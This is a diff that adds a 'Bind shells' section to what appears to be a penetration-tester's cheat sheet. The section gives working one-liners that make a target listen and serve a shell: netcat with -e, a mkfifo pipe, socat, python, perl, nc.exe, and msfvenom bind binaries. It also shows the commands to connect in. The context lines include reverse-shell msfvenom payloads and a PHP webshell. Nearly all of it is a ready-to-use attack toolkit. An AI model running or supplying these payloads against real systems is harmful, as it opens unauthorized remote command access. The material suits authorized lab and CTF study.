@@ -61,6 +61,42 @@ msfvenom -p java/jsp_shell_reverse_tcp    LHOST=$LHOST LPORT=$LPORT -f war  -o s
 msfvenom -p windows/x64/exec CMD='...'    -f msi -o evil.msi        # → [[Registry and AlwaysInstallElevated]]
 ```
 
+## Bind shells (target listens, you connect in)
+Concept, decision matrix, and troubleshooting → [[Reverse and Bind Shells]]. **No LHOST** — set only the target's
+listen port. `export RHOST=10.10.10.20 RPORT=4444`.
+
+**Payloads that make the TARGET listen:**
+```bash
+# Linux — netcat (-e), else the mkfifo bind:
+nc -lvnp 4444 -e /bin/bash
+rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc -lvnp 4444 > /tmp/f
+
+# Linux — socat bind with a clean PTY (no stty needed):
+socat TCP-LISTEN:4444,reuseaddr,fork EXEC:'/bin/bash -li',pty,stderr,setsid,sigint,sane
+
+# Linux — python (portable, self-stabilising):
+python3 -c 'import socket,os,pty;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("0.0.0.0",4444));s.listen(1);c,_=s.accept();[os.dup2(c.fileno(),f) for f in(0,1,2)];pty.spawn("/bin/bash")'
+
+# Linux — perl:
+perl -e 'use Socket;$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));setsockopt(S,SOL_SOCKET,SO_REUSEADDR,1);bind(S,sockaddr_in($p,INADDR_ANY));listen(S,5);accept(C,S);open(STDIN,">&C");open(STDOUT,">&C");open(STDERR,">&C");exec("/bin/sh -i");'
+
+# Windows — nc.exe (transfer first → [[File Transfers]]):
+nc.exe -lvnp 4444 -e cmd.exe
+
+# msfvenom bind binaries (LPORT = listen port on victim; stageless so plain nc connects):
+msfvenom -p linux/x64/shell_bind_tcp   LPORT=4444 -f elf -o bind
+msfvenom -p windows/x64/shell_bind_tcp LPORT=4444 -f exe -o bind.exe
+```
+**Connect in from Kali:**
+```bash
+nc -nv $RHOST $RPORT                                 # plain
+rlwrap nc -nv $RHOST $RPORT                           # arrow keys / history
+socat FILE:`tty`,raw,echo=0 TCP:$RHOST:$RPORT         # full PTY (matches the socat bind above)
+
+# Diagnose a failure — refused (RST) = nothing listening; timeout = firewall dropping inbound:
+nmap -Pn -p $RPORT --reason $RHOST
+```
+
 ## Web / one-line webshells
 ```php
 <?php system($_GET['c']); ?>                 // PHP:  ?c=id
